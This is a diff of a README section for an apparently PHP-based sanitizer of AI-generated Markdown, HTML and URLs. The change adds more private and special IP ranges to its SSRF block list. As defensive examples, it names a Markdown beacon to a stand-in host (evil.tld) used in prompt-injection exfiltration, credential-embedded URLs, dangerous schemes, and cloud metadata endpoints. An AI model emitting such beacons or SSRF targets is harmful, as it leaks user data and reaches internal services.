@@ -248,7 +248,7 @@ Audits and sanitizes AI-generated Markdown, HTML, and tool-call URLs:
 
 - Blocks Markdown/HTML tracking pixels (`![beacon](https://evil.tld/leak?...)`) used in prompt-injection data exfiltration.
 - Blocks dangerous schemes (`javascript:`, `data:`, `vbscript:`, `file:`, `blob:`) and embedded credentials (`https://trusted.com@evil.com`).
-- Blocks loopback, RFC1918 private networks, decimal/IPv4-mapped IPs, and cloud metadata SSRF endpoints (`169.254.169.254`, `metadata.google.internal`, `127.0.0.1`, `[::1]`).
+- Blocks loopback, RFC1918 private networks, CGNAT (`100.64.0.0/10`), NAT64 (`64:ff9b::/96`, `64:ff9b:1::/48`), site-local (`fec0::/10`), benchmarking, Teredo/6to4, multicast/documentation, decimal/IPv4-mapped/zone-scoped IPs, and cloud metadata SSRF endpoints (`169.254.169.254`, `metadata.google.internal`, `127.0.0.1`, `[::1]`).
 - Enforces `allowedDomains` and/or `groundedContext` (blocking hallucinated URLs absent from the source prompt).
 
 ```php
